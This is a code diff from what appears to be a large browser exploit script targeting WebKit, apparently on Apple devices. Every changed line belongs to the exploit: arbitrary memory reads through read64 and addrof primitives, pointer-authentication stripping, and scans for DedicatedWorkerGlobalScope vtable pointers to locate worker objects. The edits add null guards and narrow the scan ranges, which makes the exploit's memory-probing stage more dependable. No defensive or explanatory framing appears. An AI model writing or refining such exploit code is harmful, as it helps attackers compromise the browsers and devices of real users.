@@ -9506,15 +9506,17 @@ if (!device_model) {
                                         const _expv = offsets.WebCore__DedicatedWorkerGlobalScope_vtable & 0xffffffffffn; const _expv2 = (_expv + 0x2081000n) & 0xffffffffffn;           let _vt = 0n; try { _vt = read64(_expv); } catch (e) { _vt = 0n; }           print("V34 key=" + _expv.toString(16) + " key0=" + _vt.toString(16));           let _hits = 0, _where = "";           for (let _a = contexts - 0x200n; _a < contexts + 0x3000n; _a += 8n) {             let _v = 0n; try { _v = read64(_a); } catch (e) { continue; }             if ((((_v & 0xffffffffffn) === _expv) || ((_v & 0xffffffffffn) === _expv2))) { _hits++; if (_hits <= 8) _where += _a.toString(16) + " "; }           }           print("V34 hits=" + _hits + " at=" + _where);
           let _probe = 0n;
           try { _probe = read64(contexts + 0x20n); } catch (e) {}
-          let _pw = ""; for (let j = 0n; j < 0x40n; j += 8n) { let _q = 0n; try { _q = read64(_probe + j); } catch (e) { _q = 0n; } _pw += _q.toString(16) + " "; }
+          let _pw = "null";
+          if (_probe) { _pw = ""; for (let j = 0n; j < 0x40n; j += 8n) { let _q = 0n; try { _q = read64(_probe + j); } catch (e) { _q = 0n; } _pw += _q.toString(16) + " "; } }
           print("V34 e0=" + _probe.toString(16) + " w=" + _pw);
+          print("V44 probe ok");
           {
             const _vt43 = offsets.WebCore__DedicatedWorkerGlobalScope_vtable.noPAC();
             let _g = 0n;
-            try { _g = addrof(globalThis); } catch (e) { print("V43 addrof fail " + String(e)); }
+            try { _g = addrof(globalThis); } catch (e) { print("V43 addrof fail " + String(e)); } if (_g < 0x1000000000n) _g = 0n;
             print("V43 gobj=" + _g.toString(16));
             let _scan = "";
-            for (let j = 0n; j < 0x300n && !worker; j += 8n) {
+            for (let j = 0n; j < 0x280n && !worker && _g; j += 8n) {
               let _v = 0n;
               try { _v = read64(_g + j); } catch (e) { continue; }
               if (_v < 0x1000000000n || _v >= 0x800000000000n || (_v & 7n) !== 0n) continue;
@@ -9528,7 +9530,7 @@ if (!device_model) {
             }
             print("V43 scan " + _scan);
             if (!worker) {
-              for (let j = 0n; j < 0x300n && !worker; j += 8n) {
+              for (let j = 0n; j < 0x280n && !worker && _g; j += 8n) {
                 let _v = 0n;
                 try { _v = read64(_g + j); } catch (e) { continue; }
                 if (_v < 0x1000000000n || _v >= 0x800000000000n || (_v & 7n) !== 0n) continue;
